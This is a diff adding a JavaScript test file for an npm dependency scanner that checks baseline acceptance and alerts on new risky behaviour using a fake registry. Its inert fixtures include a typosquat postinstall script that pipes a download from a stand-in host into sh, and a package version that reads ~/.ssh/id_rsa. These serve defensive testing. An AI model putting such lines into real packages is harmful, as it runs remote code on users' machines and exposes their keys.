@@ -1,0 +1,75 @@
+// `baseline` e a pontuação orientada a diff, ponta a ponta e offline (registry falso, fixtures inertes).
+import test, { after } from "node:test";
+import assert from "node:assert/strict";
+import { existsSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { baselineLockfile, scanLockfile } from "../dist/scan-lock.js";
+import { installFakeRegistry, lockEntry } from "./_helpers.mjs";
+
+process.env.NPM_GUARD_CACHE_DIR = mkdtempSync(join(tmpdir(), "ng-cache-bl-"));
+
+// Ferramenta de build típica: processos, rede e eval por natureza (alerta MÉDIO, sem sinal forte).
+const TOOL = `const cp=require("child_process");const http=require("http");eval("1");module.exports={cp,http};`;
+const TOOL_STEALS = TOOL + `\nrequire("fs").readFileSync(require("os").homedir()+"/.ssh/id_rsa");`;
+
+const reg = installFakeRegistry({
+  tool: {
+    "1.0.0": { files: { "index.js": TOOL } },
+    "1.0.1": { files: { "index.js": TOOL } },
+    "1.0.2": { files: { "index.js": TOOL_STEALS } },
+  },
+  lodahs: { "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
+});
+after(() => reg.restore());
+
+function project(deps, dir = mkdtempSync(join(tmpdir(), "ng-bl-"))) {
+  const entries = Object.assign({}, ...deps.map(([n, v]) => lockEntry(n, v, { integrity: reg.integrity(n, v) })));
+  const file = join(dir, "package-lock.json");
+  writeFileSync(file, JSON.stringify({ lockfileVersion: 3, packages: { "": {}, ...entries } }));
+  return { dir, file };
+}
+const opts = (extra = {}) => ({ concurrency: 2, useCache: false, prodOnly: false, ...extra });
+
+test("baseline aceita ferramentas de build e deixa de fora pacote com sinal forte", async () => {
+  const p = project([["tool", "1.0.0"], ["lodahs", "1.0.0"]]);
+  const before = await scanLockfile(p.file, opts());
+  assert.ok(before.entries.every((e) => e.report.level !== "BAIXO"), "os dois alertam antes do baseline");
+
+  const r = await baselineLockfile(p.file, opts());
+  assert.deepEqual(r.accepted.map((a) => `${a.name}@${a.version}`), ["tool@1.0.0"]);
+  assert.deepEqual(r.excluded.map((e) => e.dep.name), ["lodahs"]);
+  assert.ok(existsSync(join(p.dir, ".npm-guard.json")));
+  assert.deepEqual(JSON.parse(readFileSync(join(p.dir, ".npm-guard.json"), "utf8")).allow, { tool: ["1.0.0"] });
+
+  const after = await scanLockfile(p.file, opts());
+  const by = Object.fromEntries(after.entries.map((e) => [e.dep.name, e]));
+  assert.equal(by.tool.allowed, true);
+  assert.equal(by.lodahs.allowed, false, "o typosquat com script perigoso continua alertando");
+});
+
+test("atualização que mantém o comportamento (1.0.0 → 1.0.1) não alerta", async () => {
+  const base = project([["tool", "1.0.0"]]);
+  const head = project([["tool", "1.0.1"]]);
+  const [e] = (await scanLockfile(head.file, opts({ baseLock: base.file }))).entries;
+  assert.equal(e.status, "atualizado");
+  assert.equal(e.report.level, "BAIXO");
+  assert.equal(e.report.score, 0);
+});
+
+test("atualização que passa a ler chave SSH (1.0.1 → 1.0.2) alerta ALTO", async () => {
+  const base = project([["tool", "1.0.1"]]);
+  const head = project([["tool", "1.0.2"]]);
+  const [e] = (await scanLockfile(head.file, opts({ baseLock: base.file }))).entries;
+  assert.equal(e.report.level, "ALTO");
+  assert.deepEqual(e.report.signals.map((s) => s.id).sort(), ["new-sensitive-path", "sensitive-path"]);
+});
+
+test("baseline não aceita pacote cuja atualização trouxe comportamento novo", async () => {
+  const p = project([["tool", "1.0.0"]]);
+  await baselineLockfile(p.file, opts()); // 1.0.0 aceito
+  project([["tool", "1.0.2"]], p.dir); // lockfile passa para a versão que lê ~/.ssh
+  const r = await baselineLockfile(p.file, opts());
+  assert.equal(r.accepted.length, 0);
+  assert.deepEqual(r.excluded.map((e) => e.dep.version), ["1.0.2"]);
+});
